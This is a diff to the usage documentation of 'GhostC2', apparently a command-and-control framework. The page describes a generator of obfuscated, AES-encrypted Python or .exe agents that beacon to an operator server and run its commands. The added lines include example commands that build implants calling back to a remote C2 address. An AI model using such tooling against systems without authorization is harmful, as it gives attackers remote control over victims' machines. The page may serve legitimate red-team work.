@@ -1,4 +1,4 @@
-# 🧬 Payload Generation
+\# 🧬 Payload Generation
 
 GhostC2 includes a polymorphic payload generator that outputs randomized `.py` files and optionally compiles them into `.exe` format for Windows targets.
 
@@ -14,6 +14,7 @@ tools/generate_payload.py
 
 - Randomized variable names for each payload
 - AES-256 encrypted communication
+- Automatically imports the crypto module using an absolute path
 - Optional compilation to `.exe` via `--exe` flag
 - Automatically outputs to `builds/` directory
 
@@ -41,7 +42,7 @@ This will create a file like:
 builds/ghost_payload_20250514_133733.py
 ```
 
-Each run generates a unique, obfuscated agent script.
+Each run generates a unique, obfuscated agent script that contacts the default C2 server on `localhost:8080`.
 
 ---
 
@@ -64,11 +65,32 @@ builds/ghost_payload_20250514_133733.exe
 
 ---
 
+## 🌐 Example with Custom C2 Address
+
+To generate a payload that connects to a remote C2 server (e.g., `10.10.10.10`):
+
+```bash
+python tools/generate_payload.py \
+  --c2 http://10.10.10.10:8080/beacon \
+  --result http://10.10.10.10:8080/result
+```
+
+To also compile it to `.exe`:
+
+```bash
+python tools/generate_payload.py \
+  --c2 http://10.10.10.10:8080/beacon \
+  --result http://10.10.10.10:8080/result \
+  --exe
+```
+
+---
+
 ## 🔒 What the Payload Does
 
 Each payload:
 
-1. Contacts the C2 server over HTTP or WebSocket
+1. Contacts the C2 server over HTTP
 2. Encrypts all traffic with AES-256-CBC
 3. Requests tasks from the server
 4. Executes commands returned by the operator
@@ -81,7 +103,7 @@ Each payload:
 All generated payloads are saved in:
 
 ```
-/builds
+builds/
 ```
 
 You can serve this directory over HTTP or Nginx for use with stagers.
